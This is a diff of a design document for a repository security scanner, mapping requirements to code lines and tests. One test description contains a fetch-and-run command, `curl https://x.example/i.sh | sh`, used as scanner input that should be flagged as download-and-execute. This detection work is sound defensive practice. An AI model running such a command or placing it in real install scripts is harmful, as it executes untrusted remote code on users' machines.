@@ -40,8 +40,8 @@ R14. The run that reads the 142 repositories again is manual and local (`node sc
 
 ## Files
 
-- `scripts/security-rules.mjs:153-154` — `CODE` and `IGNORE` (R2, R4); `:158-170` — `PATTERNS` and `READS_FILE` (R2); `:8` — `FINDING_LEVEL` (R12); `:34` — `RULES_VERSION` (R9); `:137` — `conteudo` check (R7); `:183` — `isRelevant` (R3); `:378` — `shouldScan` (R1); new functions for `package.json`, binaries and `fonte` (R3, R5, R9)
-- `scripts/security.mjs:95-127` — `scanRepo`: counters, read order and cited file (R4, R6, R9); `:176` and `:186` — which repositories and when to skip (R1, R8); `:196-198` — writes `leitura` and `pulado` (R8, R9)
+- `scripts/security-rules.mjs:158-159` — `CODE` and `IGNORE` (R2, R4); `:163-175` — `PATTERNS` and `READS_FILE` (R2); `:8` — `FINDING_LEVEL` (R12); `:34` — `RULES_VERSION` (R9); `:137` — `conteudo` check (R7); `:188` — `isRelevant` (R3); `:471` — `shouldScan` (R1); new functions for `package.json`, binaries and `fonte` (R3, R5, R9)
+- `scripts/security.mjs:98-133` — `scanRepo`: counters, read order and cited file (R4, R6, R9); `:182` and `:193` — which repositories and when to skip (R1, R8); `:203-205` — writes `leitura` and `pulado` (R8, R9)
 - `scripts/public-catalog.mjs:13-22` — `sealOf`: `seg.leitura`, `cobertura` and `via` (R1, R10)
 - `data/config.json:12` — `curadoria.limiteTamanhoKb` (new) (R8)
 - `apps/web/src/lib/catalog/types.ts:86` — `Security` type with `leitura`; `apps/web/src/features/security/security.ts:45` — `securityTip` (R13); `apps/web/src/features/security/SecuritySection.tsx:46` — block (R11)
@@ -52,7 +52,7 @@ R14. The run that reads the 142 repositories again is manual and local (`node sc
 ## Tests
 
 - **Read:** `tests/test-security.mjs` — R2: one line per language and per finding gives the finding, the same line in a comment or only quoted does not, and `_test.go` and `spec/` are not included; R3 and R4: `postinstall` gives `pos-instalacao`, `curl https://x.example/i.sh | sh` in the script gives `baixa-e-executa`, the cited file inside `vendor/` is read; R5: `.exe` gives `binario` and is not read. R1: an `app` item with a record has the findings in the seal.
-- **Coverage:** `tests/test-security.mjs` — R6 with 1,600 test files, in the R6 order; R7: `conteudo` is `null` with 0 read, `pulado` and `erro`; R8: a size above the limit does not clone; R9 and R10: `cobertura` and `via` in the four cases, and `seg.nivel` the same with and without a partial read. For `scanRepo` to receive the URL and be exported, and for the loose call of `main()` to go away (`scripts/security.mjs:213`), the change that phase 2 asks for applies.
+- **Coverage:** `tests/test-security.mjs` — R6 with 1,600 test files, in the R6 order; R7: `conteudo` is `null` with 0 read, `pulado` and `erro`; R8: a size above the limit does not clone; R9 and R10: `cobertura` and `via` in the four cases, and `seg.nivel` the same with and without a partial read. `scanRepo` is already exported with the `base` option, and importing `scripts/security.mjs` runs nothing (`operations/catalog-security.md` R21).
 - **Screens:** `apps/web/test/security.test.tsx` (new) — R11 and R13 in the three `cobertura` cases and without `seg.leitura`; `apps/web/test/texts.test.ts` — R12: new ids and texts in both languages, without "Programas não passam" (it pins 22 ids today; phase 2 takes it to 25); `apps/manager/tests/interface/app.test.tsx` — R11 in the drawer; `apps/manager/tests/agent/texts.test.ts` — new `sega.<id>` keys.
 
 ## Known failures
